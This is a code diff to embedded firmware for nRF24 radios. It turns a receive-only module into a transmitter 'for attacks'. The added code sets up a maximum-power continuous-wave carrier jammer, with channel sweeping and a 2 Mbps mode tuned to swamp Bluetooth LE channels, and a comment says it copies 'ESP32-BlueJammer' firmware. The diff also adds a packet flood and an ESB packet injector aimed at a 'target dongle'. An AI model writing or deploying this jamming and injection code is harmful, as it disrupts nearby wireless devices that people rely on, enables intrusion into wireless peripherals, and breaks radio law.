@@ -144,7 +144,7 @@ void recheck() {
 
 const AppSpec RADIOS_APP = {[] { checkExternal(false); }, nullptr, draw, nullptr, nullptr, recheck};
 
-// RX only. No TX payload, TX mode or auto-acknowledgement.
+// Receive path. The CW carrier TX path is added below for attacks.
 namespace rx24 {
 namespace {
 constexpr uint8_t CONFIG = 0, EN_AA = 1, EN_RXADDR = 2, AW = 3, CH = 5,
@@ -179,6 +179,13 @@ void setReg(int i, uint8_t addr, uint8_t value) {
   radioSPI.transfer(value);
   finishCommand(i);
 }
+
+void writeBuf(int i, uint8_t addr, const uint8_t *data, uint8_t len) {
+  beginCommand(i, 0x20 | addr);
+  for (uint8_t b = 0; b < len; ++b) radioSPI.transfer(data[b]);
+  finishCommand(i);
+}
+
 void powerDown(int i) {
   digitalWrite(radios[i].ce, LOW);
   setReg(i, CONFIG, RX_OFF);
@@ -193,6 +200,138 @@ void stop() {
   count = 0;
 }
 
+// --- Transmit side: continuous-wave carrier (attacks) ---------------------
+// Register order and values mirror the recovered ESP32-BlueJammer firmware:
+// auto-ack/retries off, 1 Mbps, max PA, then CONT_WAVE|PLL_LOCK after the
+// PLL has been powered and locked. CE stays high between channel writes, so
+// a retune produces the same chirp the original uses while sweeping.
+int startCarrierTx() {
+  stop();
+  checkExternal(false);
+  cursor = rotation = 0;
+  for (int i = 0; i < 3; ++i) {
+    if (!detected[i]) continue;
+    powerDown(i);
+    setReg(i, EN_AA, 0x00);
+    setReg(i, EN_RXADDR, 0x00);
+    setReg(i, AW, 0x03);
+    setReg(i, 0x04, 0x00);   // SETUP_RETR: no retransmit
+    setReg(i, 0x1C, 0x00);   // DYNPD
+    setReg(i, 0x1D, 0x00);   // FEATURE
+    setReg(i, STATUS, 0x70);
+    beginCommand(i, 0x20 | 0x10); // TX_ADDR = FF FF FF FF FF
+    for (int b = 0; b < 5; ++b) radioSPI.transfer(0xFF);
+    finishCommand(i);
+    setReg(i, RF_SETUP, 0x07); // 1 Mbps, RF_PWR=11 (max), SI24R1 bit
+    setReg(i, CONFIG, 0x02);   // PWR_UP=1, PRIM_RX=0, CRC off
+    delayMicroseconds(5000);   // Tpd2stby / PLL lock
+    setReg(i, RF_SETUP, 0x97); // CONT_WAVE | PLL_LOCK | 1 Mbps | max PA
+    setReg(i, CH, 0);
+    digitalWrite(radios[i].ce, HIGH);
+    Serial.printf("nrf tx %d: CONFIG=%02X RF_SETUP=%02X CH=%u\n",
+                  i, reg(i, CONFIG), reg(i, RF_SETUP), reg(i, CH));
+    used[count++] = i;
+  }
+  delay(2);
+  Serial.printf("rx24: %d transmitters, CW\n", count);
+  return count;
+}
+
+void setCarrierChannel(int radio, uint8_t channel, bool chirp) {
+  if (radio < 0 || radio > 2 || !detected[radio]) return;
+  if (channel > 125) channel = 125;
+  if (chirp) {
+    setReg(radio, CH, channel);        // CE stays high: swept carrier
+  } else {
+    digitalWrite(radios[radio].ce, LOW);
+    setReg(radio, CH, channel);
+    delayMicroseconds(130);            // let the PLL settle to a clean tone
+    digitalWrite(radios[radio].ce, HIGH);
+  }
+}
+
+// RF_SETUP for CW at 2 Mbps: CONT_WAVE | PLL_LOCK | RF_DR_HIGH | max PA.
+// The nRF24 CW path ignores packet data, but the data-rate bit still sets the
+// GFSK filter width, so 2 Mbps puts more energy across a 2 MHz BLE channel.
+void setCarrierRate2M() {
+  for (int i = 0; i < count; ++i) setReg(used[i], RF_SETUP, 0x9F);
+  if (count) Serial.printf("nrf tx: 2M CW radio %d RF_SETUP=%02X\n", used[0], reg(used[0], RF_SETUP));
+}
+
+void setCarrierRate1M() {
+  for (int i = 0; i < count; ++i) {
+    setReg(used[i], RF_SETUP, 0x97);   // CONT_WAVE|PLL_LOCK|1M|PA=11 (max)
+    Serial.printf("nrf tx: radio %d RF_SETUP=%02X (PA max)\n", used[i], reg(used[i], RF_SETUP));
+  }
+}
+
+void stopCarrierTx() { stop(); }
+
+int carrierRadio(int slot) { return slot >= 0 && slot < count ? used[slot] : -1; }
+
+
+// Normal ESB packet transmitter. Auto-ack and retries are off so a flood or a
+// one-shot inject cannot stall waiting for an ACK from the target dongle.
+static void txConfig(int i, uint8_t channel) {
+  powerDown(i);
+  setReg(i, EN_AA, 0x00);
+  setReg(i, EN_RXADDR, 0x01);   // pipe 0 for TX_ADDR/RX_ADDR_P0 mirror
+  setReg(i, AW, 0x03);          // 5-byte address
+  setReg(i, 0x04, 0x00);        // SETUP_RETR
+  setReg(i, 0x1C, 0x00);
+  setReg(i, 0x1D, 0x00);
+  setReg(i, STATUS, 0x70);
+  setReg(i, RF_SETUP, 0x07);    // 1 Mbps, max PA
+  setReg(i, CH, channel);
+  setReg(i, CONFIG, 0x0E);      // PWR_UP, TX, CRC 2-byte, no RX
+  delayMicroseconds(5000);
+}
+
+int startPacketFlood(int radio, uint8_t channel, const uint8_t *payload, uint8_t len) {
+  if (radio < 0 || radio > 2 || !detected[radio]) return 0;
+  if (channel > 125) channel = 125;
+  if (len > 32) len = 32;
+  txConfig(radio, channel);
+  const uint8_t ff[5] = {0xFF,0xFF,0xFF,0xFF,0xFF};
+  writeBuf(radio, 0x10, ff, 5); // TX_ADDR
+  beginCommand(radio, 0xA0);    // W_TX_PAYLOAD
+  for (uint8_t b = 0; b < len; ++b) radioSPI.transfer(payload ? payload[b] : 0xFF);
+  finishCommand(radio);
+  beginCommand(radio, 0xE3);    // REUSE_TX_PL: repeat without the MCU
+  finishCommand(radio);
+  digitalWrite(radios[radio].ce, HIGH);
+  Serial.printf("rx24: packet flood on radio %d ch%u\n", radio, channel);
+  return 1;
+}
+
+void stopPacketFlood() {
+  for (int i = 0; i < 3; ++i) powerDown(i);
+}
+
+bool sendEsb(int radio, uint8_t channel, const uint8_t addr[5],
+             const uint8_t *payload, uint8_t len) {
+  if (radio < 0 || radio > 2 || !detected[radio] || !addr) return false;
+  if (channel > 125) channel = 125;
+  if (len > 32) len = 32;
+  txConfig(radio, channel);
+  writeBuf(radio, 0x10, addr, 5); // TX_ADDR
+  writeBuf(radio, 0x0A, addr, 5); // RX_ADDR_P0 (auto-ack mirror; AA is off)
+  setReg(radio, 0x11, len);       // RX_PW_P0
+  beginCommand(radio, 0xE1);       // FLUSH_TX
+  finishCommand(radio);
+  setReg(radio, STATUS, 0x70);
+  beginCommand(radio, 0xA0);       // W_TX_PAYLOAD
+  for (uint8_t b = 0; b < len; ++b) radioSPI.transfer(payload ? payload[b] : 0);
+  finishCommand(radio);
+  digitalWrite(radios[radio].ce, HIGH);
+  delayMicroseconds(12);
+  digitalWrite(radios[radio].ce, LOW);
+  delayMicroseconds(120);
+  setReg(radio, STATUS, 0x70);
+  beginCommand(radio, 0xE1);
+  finishCommand(radio);
+  return true;
+}
 int start() {
   stop();
   checkExternal(false);
